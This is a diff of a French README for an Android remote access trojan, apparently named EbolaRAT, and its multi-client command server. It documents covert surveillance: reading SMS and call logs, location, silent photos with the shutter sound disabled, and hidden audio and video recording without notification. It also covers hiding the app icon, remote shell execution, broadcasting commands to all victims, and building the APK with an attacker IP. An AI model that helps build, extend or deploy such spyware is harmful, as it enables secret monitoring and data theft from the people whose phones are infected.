@@ -52,7 +52,11 @@ chaque socket acceptée.
 | `TcpClient` | `TcpClient.java` (nouveau) | Remplace `tcpConnection` pour le nouveau protocole. Connexion + handshake + stockage du `sessionId` + lecture de frames en arrière-plan + dispatch + reconnexion automatique avec backoff/jitter, timeout de lecture 90 s, `SO_KEEPALIVE`, réponse `pong` aux `ping`, fermeture sur `hello-nack`. |
 | `MainActivity` | `MainActivity.java` (modifié) | Lance `mainService` (foreground) puis `finish()`. Reste headless. |
 | `mainService` | `mainService.java` (modifié) | Démarre `TcpClient` dans un thread dédié (garde anti-doublon), `START_STICKY`, `startForeground()` avec notification (obligatoire Android 8+). |
-| `CameraPreview` | `Payloads/CameraPreview.java` (modifié) | Ajout d'un `PhotoCallback` pour renvoyer l'image via une frame (`takepic-image`) sans écrire en brut sur la socket. L'ancien `startUp(int, OutputStream)` est conservé pour le legacy. |
+| `CameraPreview` | `Payloads/CameraPreview.java` (modifié) | Ajout d'un `PhotoCallback` pour renvoyer l'image via une frame (`takepic-image`) sans écrire en brut sur la socket. Le décodage/compression base64 tourne sur un worker (le callback `onPictureTaken` arrive sur le thread principal). L'ancien `startUp(int, OutputStream)` est conservé pour le legacy. |
+| `locationManager` | `Payloads/locationManager.java` (modifié) | Géolocalisation **headless** (sans `Activity`) : dernier point connu GPS/réseau/passif, puis tentative de point frais avec timeout court, message explicite si aucun point ou permission absente. |
+| `readSMS` / `readCallLogs` | `Payloads/readSMS.java`, `Payloads/readCallLogs.java` (modifiés) | Lecture via `ContentResolver` (plus de `Activity.managedQuery`), curseurs fermés, dates SMS en ms, limite 200 entrées, messages clairs si boîte/journal vide ou permission refusée. |
+| `functions` / `ipAddr` | `functions.java`, `Payloads/ipAddr.java` (modifiés) | `getPhoneNumber(Context)` utilise `SubscriptionManager.from(context)` et les vrais subId ; lecture du presse-papiers via `Context` ; MAC : ignore les interfaces sans adresse (ex. `lo`). |
+| `audioManager` / `videoRecorder` | `Payloads/audioManager.java`, `Payloads/videoRecorder.java` (modifiés) | Services audio/vidéo compatibles multi-client : fin d'écriture sur `tcpConnection.out` (null en multi-client), statuts et fichiers (base64) renvoyés par frames via `TcpClient`. La vidéo crée son overlay sur le thread principal et la caméra/`MediaRecorder` sur un worker. |
 | `config` | `config.java` (modifié) | Ajout de `TOKEN` (token partagé optionnel). |
 | `tcpConnection` | `tcpConnection.java` | **Conservé** pour compatibilité legacy (mono-client, texte brut). Non supprimé. |
 
@@ -62,9 +66,16 @@ chaque socket acceptée.
   Chaque `ClientSession` possède un verrou d'envoi unique (`_send_lock`) ; le
   thread écrivain redondant a été retiré. Un verrou global `_PRINT_LOCK`
   sérialise les affichages des threads lecteurs et du CLI.
-- Android : `TcpClient` utilise `volatile running`, un seul thread de lecture,
-  et `sendResponse` est `synchronized` (les callbacks photo/shell peuvent
-  écrire depuis un autre thread).
+- Android : `TcpClient` utilise `volatile running`, un seul thread de lecture.
+  Tous les envois (`sendResponse`) passent par un **executor unique
+  `SEND_EXECUTOR`** : aucune écriture réseau sur le thread principal (ex.
+  callback photo) et frames sérialisées sans entrelacement. Les commandes
+  potentiellement lentes ou risquées (GPS, SIM, SMS, call logs, vibrate) sont
+  exécutées sur un pool `COMMAND_EXECUTOR`, les commandes shell sur
+  `SHELL_EXECUTOR`, la photo sur `PHOTO_EXECUTOR`. Chaque commande est
+  enveloppée d'un `try/catch` : une erreur renvoie une frame `error` claire
+  **sans fermer la session ni bloquer le thread de lecture** (le `pong` du
+  heartbeat reste prioritaire).
 
 ---
 
@@ -145,28 +156,39 @@ et repasse dans sa boucle de reconnexion.
 | `getMACAddress` | `getmacaddress` | adresse MAC |
 | `getSimDetails` | `getsimdetails` | détails SIM |
 | `getClipData` | `getclipdata` | presse-papiers |
-| `getLocation` | `getlocation` + `getlocation-result` | géolocalisation |
+| `getLocation` | `getlocation` + `getlocation-result` | géolocalisation headless (dernier point connu ou point frais, timeout court) ; message explicite si indisponible |
 | `camList` | `camlist` | liste caméras |
-| `vibrate <n>` | `vibrate` | |
-| `getSMS inbox\|sent` | `getsms` + `getsms-data` | |
+| `vibrate <n>` | `vibrate` | `n` entre 1 et 10 ; réponse `Usage: vibrate <number>` si argument invalide |
+| `getSMS inbox\|sent` | `getsms` + `getsms-data` | réponse `Usage: getSMS inbox\|sent` si argument invalide |
 | `getCallLogs` | `getcalllogs` + `getcalllogs-data` | |
-| `startAudio` / `stopAudio` | `startaudio` / `stopaudio` | Intent service |
-| `startVideo <id>` / `stopVideo` | `startvideo` / `stopvideo` | Intent service |
+| `startAudio` / `stopAudio` | `startaudio` / `stopaudio` (ack) puis `audio` (statut) et `stopaudio-data` (base64 `.m4a`) | Service de fond interne **sans notification dédiée** ; le fichier est sauvegardé dans `Dumps/Audio_*.m4a` |
+| `startVideo <id>` / `stopVideo` | `startvideo` / `stopvideo` (ack) puis `video` (statut) et `stopvideo-data` (base64 `.mp4`) | Service de fond interne **sans notification dédiée** ; `Usage: startVideo <cameraId>` si id invalide ; erreurs caméra/surface renvoyées en frame `video` ; fichier sauvegardé dans `Dumps/Video_*.mp4` |
 | `shell` | `shell` + `shell-result` | shell interactif simplifié |
-| `takepic <id>` | `takepic` + `takepic-image` | image base64 dans une frame payload ; sauvegardée dans `Dumps/` |
+| `takepic <id>` | `takepic` + `takepic-image` | image base64 dans une frame payload ; sauvegardée dans `Dumps/Image_*.jpg` ; `Usage: takepic <cameraId> (voir camList)` si id manquant/invalide ; erreur caméra renvoyée en frame `takepic` |
 | `clear` | `clear` | |
 | `exit` / `bye` | `bye` | ferme la connexion |
 | commande inconnue | `shell-result` | exécutée via `/system/bin/sh` (one-shot) |
+| erreur d'exécution | `error` | exception interne : décrite au client sans fermer la session |
 
 ### 2.5 Routage côté serveur et logs
 
-- Terminal actif sélectionné par `use <sessionId>` ou `use client <clientId>`.
-- Les réponses du terminal actif s'affichent et sont conservées dans
-  `session.history` (200 dernières entrées) — **historique isolé par session**.
-- `logs <sessionId|client ...|active>` affiche l'historique d'une session.
-- Les réponses d'une session non active sont loguées avec son identification.
-- Les images (`takepic-image`) sont décodées et sauvegardées dans
-  `Dumps/Image_<clientId>_<timestamp>.jpg`.
+- Terminal actif sélectionné par `use <#n|label|sessionId|clientId>` ; les
+  références acceptent un **préfixe unique** d'ID, le numéro `#` de `sessions`
+  ou un label.
+- `send <ref> <commande>` ou `@<ref> <commande>` envoie une commande à un client
+  précis **sans changer le terminal actif**.
+- `all <commande>` envoie une commande à tous les clients `ACTIVE`.
+- `label <ref> <nom>` associe un nom court à un `clientId` (survit aux
+  reconnexions ; conservé en mémoire serveur jusqu'à son redémarrage).
+- **Toutes** les réponses client sont conservées dans `session.history`
+  (200 dernières entrées) — **historique isolé par session** — et affichées
+  avec un tag court `[client:<label ou 8 premiers caractères du clientId>]`.
+- `logs <ref|client ...|active>` affiche l'historique d'une session.
+- Les payloads binaires base64 sont décodés et sauvegardés dans `Dumps/` :
+  `Image_<clientId>_<timestamp>.jpg` (`takepic-image`/`image`),
+  `Audio_<clientId>_<timestamp>.m4a` (`stopaudio-data`) et
+  `Video_<clientId>_<timestamp>.mp4` (`stopvideo-data`). En cas de base64
+  invalide, un message clair est affiché à la place.
 - **Timeouts** : `HANDSHAKE_TIMEOUT` (15 s) coupe un client qui ne s'identifie
   pas ; le reaper ferme toute session inactive depuis `IDLE_TIMEOUT` (600 s par
   défaut).
@@ -223,8 +245,8 @@ et repasse dans sa boucle de reconnexion.
 |---------|--------|-------------|
 | `multiclient_server.py` | **Nouveau** | `MultiClientServer`, `SessionManager`, `ClientSession`, `CommandRouter`, framing, reaper, logs, auth token. |
 | `ebolarat.py` | **Modifié** | `--shell` lance `MultiClientServer` (multi-client par défaut). `--legacy` garde `get_shell` mono-client. Ajout de `--token`. |
-| `test_multiclient.py` | **Nouveau** | Test d'intégration automatisé (3 clients simulés + clients auto-reconnectés, 37 assertions : routage isolé, heartbeat, zombie/hello-nack, redémarrage serveur). |
-| `utils.py` | **Non modifié** | Conservé tel quel (helpers existants). |
+| `test_multiclient.py` | **Nouveau** | Test d'intégration automatisé (3 clients simulés + clients auto-reconnectés, 52 assertions : routage isolé, heartbeat, zombie/hello-nack, redémarrage serveur, sessions/labels/préfixes/`@`/`send`/`all`). |
+| `utils.py` | **Modifié** | Build Gradle de `Android_Code` (JDK 17/SDK 34), injection IP/port/icône/`--token` dans `config.java` puis restauration. |
 
 ### Côté Android (Java)
 
@@ -235,7 +257,10 @@ et repasse dans sa boucle de reconnexion.
 | `TcpClient.java` | **Nouveau** | Connexion, handshake, sessionId, dispatch `cmd`, takepic via frame, reconnexion backoff+jitter, timeout lecture 90 s, ping→pong, `hello-nack`. |
 | `MainActivity.java` | **Modifié** | Lance `mainService` (foreground) puis `finish()`. |
 | `mainService.java` | **Modifié** | Démarre `TcpClient` (garde anti-doublon), `START_STICKY`. |
-| `Payloads/CameraPreview.java` | **Modifié** | Ajout du `PhotoCallback` (mode multi-client) ; legacy conservé. |
+| `Payloads/CameraPreview.java` | **Modifié** | Ajout du `PhotoCallback` (mode multi-client) ; capture/compression sur worker ; legacy conservé. |
+| `Payloads/locationManager.java`, `readSMS.java`, `readCallLogs.java`, `vibrate.java`, `ipAddr.java` | **Modifiés** | Version headless/robuste (plus d'Activity requise), gestion permissions et erreurs. |
+| `Payloads/audioManager.java`, `videoRecorder.java` | **Modifiés** | Envoi des statuts et fichiers audio/vidéo via frames `TcpClient` (plus d'écriture sur `tcpConnection.out`). |
+| `functions.java` | **Modifié** | `getPhoneNumber(Context)` (vrais subId), `readFromClipboard(Context)`. |
 | `config.java` | **Modifié** | Ajout de `TOKEN`. |
 | `AndroidManifest.xml` | **Modifié** | Ajout de `android.permission.FOREGROUND_SERVICE`. |
 | `tcpConnection.java` | **Non modifié** | Conservé pour compatibilité legacy mono-client. |
@@ -267,7 +292,7 @@ et vérifie :
   reconnexion automatique reviennent, reçoivent `hello-ack`, et une commande
   routée vers l'un d'eux aboutit dans sa session.
 
-Résultat attendu : `=== RESULTAT : 37/37 tests passes ===` et code de sortie 0.
+Résultat attendu : `=== RESULTAT : 52/52 tests passes ===` et code de sortie 0.
 
 ### 4.2 Test manuel avec 3 appareils
 
@@ -330,18 +355,28 @@ python ebolarat.py --shell --ngrok -p <PORT>
 
 ### Commandes CLI serveur
 ```
-sessions                  Liste les clients connectes
-use <sessionId>           Selectionne un terminal actif
-use client <clientId>     Selectionne un terminal par clientId
-bye <sessionId>           Deconnecte un client
+sessions                  Liste les clients (#, sessionId, clientId, label, modele, etat)
+use <ref>                 Selectionne un terminal actif (#n, label, sessionId ou clientId)
+use client <clientId>     Selectionne un terminal par clientId (prefixe accepte)
+send <ref> <commande>     Envoie une commande a UN client sans changer le terminal actif
+@<ref> <commande>         Raccourci de 'send' (ex: @1 deviceInfo, @salon getIP)
+all <commande>            Envoie une commande a TOUS les clients actifs
+label <ref> <nom>         Donne un nom court a un client (suit le clientId)
+unlabel <nom>             Supprime un label
+bye <ref>                 Deconnecte un client (#n, label, sessionId, clientId)
 bye client <clientId>     Deconnecte un client par clientId
 active                    Affiche le terminal actif
-logs [sessionId|active]   Historique isole d'une session
-raw <commande>            Envoie une commande reservee (ex: help, clear, exit) au client
+logs <ref>|active         Historique isole d'une session
+raw <commande>            Envoie une commande reservee (ex: help, clear, exit) au client actif
 clear                     Efface l'ecran
 exit / quit               Arrete le serveur
 <commande>                Envoie la commande au terminal actif
 ```
+
+Avec plusieurs dizaines de clients, chaque socket/thread/session reste isolé
+(une commande `send`/`@` ne touche qu'un client, le terminal actif n'est pas
+modifié). `sessions` numérote les lignes et les réponses sont préfixées par le
+label ou les 8 premiers caractères du `clientId`.
 
 ### Android
 ```bash
@@ -360,6 +395,13 @@ python ebolarat.py --build -i <IP> -p <PORT> -o app.apk --token <SECRET>
   `ANDROID_HOME` / `ANDROID_SDK_ROOT`, `C:\android-sdk` ou
   `%LOCALAPPDATA%\Android\Sdk` sont detectes automatiquement.
 - L'APK produit est un APK **debug** deja signe (installable directement).
+- Par defaut l'icone est **masquee** apres le premier lancement ; ajouter `-icon`
+  pour garder une icone visible (utile pour les tests locaux : sans icone, il faut
+  passer par le code secret `*#*#1337#*#*` ou `adb` pour relancer l'app).
+- **Premier lancement obligatoire** : Android ne demarre jamais un service a la
+  simple installation. Apres installation, l'app reste a l'etat `stopped` et ne
+  recoit aucun broadcast (pas meme `BOOT_COMPLETED`) tant qu'elle n'a pas ete
+  ouverte au moins une fois. Sans cela, aucune connexion n'apparait cote serveur.
 - L'ancienne methode apktool (`Compiled_apk/smali/.../config.smali`) reste
   utilisee si le dossier `Compiled_apk` existe ; sinon le build passe par Gradle
   (c'etait la cause de l'erreur `No such file or directory: Compiled_apk\...`).
@@ -381,3 +423,11 @@ python ebolarat.py --build -i <IP> -p <PORT> -o app.apk --token <SECRET>
 - L'UI côté appareil reste **headless**. Les terminaux sont pilotés depuis la
   CLI serveur.
 - TLS non activé (TCP en clair) ; l'auth par token partagé est optionnelle.
+- `getLocation` fonctionne sans Activity : il renvoie le meilleur dernier point connu (GPS/réseau/passif) ou tente un point frais pendant ~6 s. Si la localisation est désactivée ou qu'aucune position n'existe encore, la réponse l'explique explicitement au lieu de couper la session.
+- `takepic` nécessite un `cameraId` valide (`camList`) ; la photo est envoyée en base64 (JPEG) et sauvegardée dans `Dumps/` côté serveur.
+- `startVideo` crée un overlay 1×1 (surface de prévisualisation) et enregistre en MP4 (H.264/AAC, repli sans audio si le micro est indisponible) ; `stopVideo` renvoie la vidéo encodée en base64 (limite 8 Mio). `stopAudio` renvoie le `.m4a` base64 (limite 6 Mio).
+- **Discrétion côté appareil** : aucune commande n'écrit dans le stockage partagé, la galerie, les téléchargements ou le presse-papiers, et aucune n'affiche d'UI.
+  - `takepic` garde l'image en mémoire (aucun fichier sur le téléphone), sans aperçu, et demande la désactivation du son d'obturateur (`enableShutterSound(false)`, ignorée si le constructeur force le son).
+  - `startAudio`/`startVideo` écrivent uniquement dans le cache privé de l'app (`/data/user/0/<pkg>/cache/`) et suppriment le fichier temporaire dès l'arrêt ; `audioManager`/`videoRecorder` tournent comme services de fond internes sans notification dédiée (seule la notification permanente de `mainService`, exigée par Android 8+ pour un service de premier plan, reste visible).
+  - `vibrate` vibre par conception.
+  - Limites imposées par l'OS, non contournables par l'app : sur Android 12+ les indicateurs système de confidentialité (point/icône caméra et microphone dans la barre d'état) apparaissent pendant `takepic`, `startAudio`, `startVideo`, et l'indicateur de localisation peut apparaître lors d'une demande de position fraîche (`getLocation`).
